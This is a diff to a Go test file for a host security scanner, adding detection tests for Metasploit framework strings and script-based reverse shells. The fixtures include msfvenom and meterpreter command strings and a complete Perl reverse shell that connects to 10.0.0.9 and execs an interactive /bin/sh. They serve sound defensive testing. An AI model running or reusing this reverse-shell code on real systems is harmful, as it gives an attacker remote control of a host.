@@ -14,6 +14,32 @@ import (
 	"aether/internal/scanner"
 )
 
+func TestFrameworkReferencesAreContextual(t *testing.T) {
+	for _, content := range []string{
+		"msfvenom -p linux/x64/shell_reverse_tcp",
+		"meterpreter > help", "use exploit/multi/handler", "windows/x64/meterpreter/reverse_tcp",
+	} {
+		matches := scanner.CheckAllSuspiciousScriptContent("/usr/local/bin/payload-builder.sh", []byte("#!/bin/sh\n"+content), nil, config.NewDefaultConfig())
+		found := false
+		for _, m := range matches {
+			if m.Name != "Linux_Malware_Botnet_Framework_Strings" {
+				continue
+			}
+			found = true
+			if m.Severity != report.SeverityWarning || m.Score != 60 {
+				t.Fatalf("framework reference over-escalated: %+v", m)
+			}
+			f := report.NewFinding("filesystem", m.Severity, "/usr/local/bin/payload-builder.sh", m.Reason, m.Name)
+			if report.DetermineVerdict(&f, nil, true, false, false, nil) != report.VerdictSuspicious {
+				t.Fatalf("framework string alone establishes compromise: %+v", f)
+			}
+		}
+		if !found {
+			t.Fatalf("native framework reference not recorded: %q", content)
+		}
+	}
+}
+
 func TestCheckELFInTempOrDev(t *testing.T) {
 	elfHeader := []byte{0x7f, 'E', 'L', 'F', 0x02, 0x01, 0x01, 0x00}
 	nonELFHeader := []byte{'#', '!', '/', 'b', 'i', 'n', '/', 's', 'h'}
@@ -226,6 +252,19 @@ func TestCheckSuspiciousScriptContent(t *testing.T) {
 	m6 := scanner.CheckSuspiciousScriptContent("/tmp/py.sh", pyRevShell, nil, cfg)
 	if m6 == nil || m6.Severity != report.SeverityAlert || m6.Name != "Script_Reverse_Shell_Inline" {
 		t.Errorf("expected Script_Reverse_Shell_Inline ALERT for python rev shell, got: %+v", m6)
+	}
+
+	// 6b. Perl script-file reverse shell (use Socket + connect + exec /bin/sh)
+	perlRevShell := []byte("#!/usr/bin/perl\nuse Socket;\n$i=\"10.0.0.9\";\n$p=4502;\nsocket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));\nif(connect(S,sockaddr_in($p,inet_aton($i)))){\n  open(STDIN,\">&S\");\n  open(STDOUT,\">&S\");\n  exec(\"/bin/sh -i\");\n}\n")
+	m6b := scanner.CheckSuspiciousScriptContent("/tmp/perlrev.pl", perlRevShell, nil, cfg)
+	if m6b == nil || m6b.Severity != report.SeverityAlert || m6b.Name != "Script_Reverse_Shell_Inline" {
+		t.Errorf("expected Script_Reverse_Shell_Inline ALERT for perl file rev shell, got: %+v", m6b)
+	}
+
+	// 6c. Perl network client WITHOUT shell exec must not fire the file-form branch
+	perlClient := []byte("#!/usr/bin/perl\nuse Socket;\nuse IO::Handle;\nsocket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));\nconnect(S,sockaddr_in(80,inet_aton(\"10.0.0.2\")));\nprint S \"GET / HTTP/1.0\\r\\n\\r\\n\";\nwhile(<S>){print;}\n")
+	if m6c := scanner.CheckSuspiciousScriptContent("/tmp/perlget.pl", perlClient, nil, cfg); m6c != nil && m6c.Name == "Script_Reverse_Shell_Inline" {
+		t.Errorf("perl HTTP client must not trigger Script_Reverse_Shell_Inline, got: %+v", m6c)
 	}
 
 	// 7. Generic PHP webshell
@@ -590,8 +629,8 @@ func TestCheckSuspiciousScriptContent_PackageOwnedTrojanAndBenign(t *testing.T) 
 	if finding.Confidence != report.ConfidenceHigh {
 		t.Errorf("expected ConfidenceHigh, got: %s", finding.Confidence)
 	}
-	if finding.EvidenceRecord == nil || finding.EvidenceRecord.PackageStatus != "modified_package" {
-		t.Errorf("expected PackageStatus 'modified_package', got: %+v", finding.EvidenceRecord)
+	if finding.EvidenceRecord == nil || finding.EvidenceRecord.PackageStatus != "owned_unverified" {
+		t.Errorf("expected owned_unverified without a checked package digest, got: %+v", finding.EvidenceRecord)
 	}
 
 	// 2. Legitimate package-owned Python library -> MUST produce nil (clean)
